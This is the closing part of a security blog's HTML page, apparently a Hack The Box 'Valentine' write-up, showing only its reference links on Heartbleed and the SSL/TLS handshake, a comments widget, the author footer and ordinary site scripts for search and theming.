+<li><a href="https://www.exploit-db.com/exploits/32764">OpenSSL 1.0.1f TLS Heartbeat Extension - 'Heartbleed' Memory Disclosure (Multiple SSL/TLS Versions) - Multiple remote Exploit</a></li>
+<li><a href="https://www.cisco.com/c/en/us/support/docs/security-vpn/secure-socket-layer-ssl/116181-technote-product-00.html">SSL Introduction with Sample Transaction and Packet Exchange - Cisco</a></li>
+<li><a href="https://qiita.com/n-i-e/items/41673fd16d7bd1189a29">Reviewing the SSL/TLS (SSL3.0–TLS1.2) Handshake - Qiita</a></li>
+<li><a href="https://qiita.com/silverskyvicto/items/dca3d4b985829b4b5f1f">Building OpenSSL from source - Qiita</a></li>
+</ul>
+</div><section class="comments" aria-labelledby="comments-title" data-astro-cid-nuen6n26><div class="comments-heading" data-astro-cid-nuen6n26><h2 id="comments-title" data-astro-cid-nuen6n26><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-message-square" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M22 17a2 2 0 0 1-2 2H6.828a2 2 0 0 0-1.414.586l-2.202 2.202A.71.71 0 0 1 2 21.286V5a2 2 0 0 1 2-2h16a2 2 0 0 1 2 2z"></path></svg>Comments</h2><a href="https://github.com/kash1064/Kaeru-no-Himitsukichi-Public/discussions" lang="en" data-astro-cid-nuen6n26>GitHub Discussions <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nuen6n26="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a></div><p data-astro-cid-nuen6n26>Sign in with GitHub to comment.</p><div id="comments" class="giscus" data-repo="kash1064/Kaeru-no-Himitsukichi-Public" data-repo-id="R_kgDOIVBBDA" data-category="Announcements" data-category-id="DIC_kwDOIVBBDM4C7HMf" data-mapping="specific" data-term="hackthebox-linux-valentine-en" data-strict="1" data-lang="en" data-reactions-enabled="1" data-emit-metadata="0" data-input-position="top" data-loading="lazy" data-astro-cid-nuen6n26></div></section><script type="module">var e=document.documentElement,t=`https://giscus.app`,n=()=>e.dataset.theme===`dark`?`dark_dimmed`:`light`;document.querySelectorAll(`.comments .giscus`).forEach(r=>{function i(){r.querySelector(`iframe`)?.contentWindow?.postMessage({giscus:{setConfig:{theme:n()}}},t)}function a(n){n.origin===t&&n.data?.giscus?.resizeHeight&&n.source===r.querySelector(`iframe`)?.contentWindow&&(window.removeEventListener(`message`,a),i(),new MutationObserver(i).observe(e,{attributeFilter:[`data-theme`]}))}window.addEventListener(`message`,a);let o=document.createElement(`script`);o.src=t+`/client.js`,o.async=!0,o.crossOrigin=`anonymous`,Object.assign(o.dataset,r.dataset,{theme:n()}),o.onerror=()=>{window.removeEventListener(`message`,a),r.textContent=e.lang===`en`?`Could not load comments.`:`コメントを読み込めませんでした。`},r.after(o)});</script></article></main><footer class="site-footer" data-astro-cid-nns7i3if><div class="wrap" data-astro-cid-nns7i3if><section class="footer-profile" aria-label="About the author" data-astro-cid-nns7i3if><img class="site-icon" src="/icon.png" width="88" height="88" alt="" loading="lazy" data-astro-cid-nns7i3if><div class="identity" data-astro-cid-nns7i3if><h2 lang="ja" data-astro-cid-nns7i3if>かしわば</h2><span data-astro-cid-nns7i3if>@kash1064</span></div><p data-astro-cid-nns7i3if>I used to work in reverse engineering. Now I’m exploring local LLMs. I’m a fan of WinDbg and antivirus software.</p><a class="more" href="/about/" lang="en" data-astro-cid-nns7i3if>Profile <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M5 12h14"></path><path d="m12 5 7 7-7 7"></path></svg></a></section><nav class="footer-links" aria-label="Links" lang="en" data-astro-cid-nns7i3if><h2 data-astro-cid-nns7i3if>Links</h2><a href="https://github.com/kash1064" rel="me" data-astro-cid-nns7i3if>GitHub <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="https://x.com/kash1064" rel="me" data-astro-cid-nns7i3if>X <svg xmlns="http://www.w3.org/2000/svg" width="16" height="16" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up-right" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M7 7h10v10"></path><path d="M7 17 17 7"></path></svg></a><a href="/rss.xml" data-astro-cid-nns7i3if>RSS <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-rss" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="M4 11a9 9 0 0 1 9 9"></path><path d="M4 4a16 16 0 0 1 16 16"></path><circle cx="5" cy="19" r="1"></circle></svg></a></nav><div class="footer-base" data-astro-cid-nns7i3if><a href="/" class="copyright" lang="ja" data-astro-cid-nns7i3if>© 2026 かえるのひみつきち</a><a href="#top" lang="en" data-astro-cid-nns7i3if>Back to top <svg xmlns="http://www.w3.org/2000/svg" width="15" height="15" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-arrow-up" aria-hidden="true" data-astro-cid-nns7i3if="true"><path d="m5 12 7-7 7 7"></path><path d="M12 19V5"></path></svg></a></div></div></footer><dialog id="search" aria-label="Search articles" data-index="/search.json"><div class="search-box"><svg xmlns="http://www.w3.org/2000/svg" width="21" height="21" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-search" aria-hidden="true"><path d="m21 21-4.34-4.34"></path><circle cx="11" cy="11" r="8"></circle></svg><input autofocus type="search" aria-label="Keyword" placeholder="Title, description or tag"><form method="dialog"><button class="icon-button" aria-label="Close"><svg xmlns="http://www.w3.org/2000/svg" width="22" height="22" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round" class="lucide lucide-x" aria-hidden="true"><path d="M18 6 6 18"></path><path d="m6 6 12 12"></path></svg></button></form></div><p class="search-status" role="status"></p><div class="results"></div></dialog><script type="module">var e=document.documentElement,t=document.querySelector(`.theme`);t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`)),t.onclick=()=>{e.dataset.theme=e.dataset.theme===`dark`?`light`:`dark`,t.setAttribute(`aria-pressed`,String(e.dataset.theme===`dark`));try{localStorage.setItem(`theme`,e.dataset.theme)}catch{}};var n=document.querySelector(`.nav-toggle`),r=document.querySelector(`nav`);function i(e){r.classList.toggle(`open`,e),n.setAttribute(`aria-expanded`,String(e))}n.onclick=()=>i(!r.classList.contains(`open`)),document.addEventListener(`click`,e=>{e.target instanceof Node&&!n.contains(e.target)&&i(!1)});var a=document.querySelector(`#search`),o=a.querySelector(`input`),s=a.querySelector(`.results`),c=a.querySelector(`.search-status`),l=e.lang===`en`,u,d=e=>e.normalize(`NFKC`).toLowerCase();function f(){if(!u)return;let e=d(o.value).trim().split(/\s+/),t=u.filter(t=>{let n=d([t.title,t.description,...t.tags].join(` `));return e.every(e=>n.includes(e))});c.textContent=l?`${t.length} results`:`${t.length} 件の記事`,s.replaceChildren(...t.map(e=>{let t=document.createElement(`a`);t.href=e.url,t.textContent=e.title;let n=document.createElement(`small`);return n.textContent=[e.date,...e.tags].join(` · `),t.append(n),t})),s.scrollTop=0}async function p(){if(i(!1),a.showModal(),o.focus(),!u){c.textContent=l?`Loading…`:`読み込み中…`;try{let e=await fetch(a.dataset.index);if(!e.ok)throw Error();u=await e.json(),f()}catch{c.textContent=l?`Could not load the article index.`:`記事を読み込めませんでした。`}}}document.querySelector(`.search-opener`).onclick=p,a.addEventListener(`click`,e=>{e.target===a&&a.close()}),o.oninput=f,o.onkeydown=e=>{e.key===`Enter`&&!e.isComposing&&s.querySelector(`a`)?.click()},document.addEventListener(`keydown`,e=>{e.key===`Escape`&&i(!1),e.key!==`/`||a.open||e.ctrlKey||e.metaKey||e.target instanceof HTMLElement&&e.target.closest(`input, textarea, select, [contenteditable]`)||(e.preventDefault(),p())});</script></body></html><script type="module">document.querySelectorAll(`.prose pre`).forEach(e=>{let t=document.createElement(`button`),n=document.documentElement.lang===`en`,r=n?`Copy`:`コピー`;t.textContent=r,t.onclick=async()=>{try{await navigator.clipboard.writeText(e.querySelector(`code`)?.textContent||``),t.textContent=n?`Copied`:`コピーしました`}catch{t.textContent=n?`Copy failed`:`コピーできませんでした`}setTimeout(()=>t.textContent=r,1800)};let i=document.createElement(`div`);i.className=`code-block`,e.replaceWith(i),i.append(t,e)});</script>
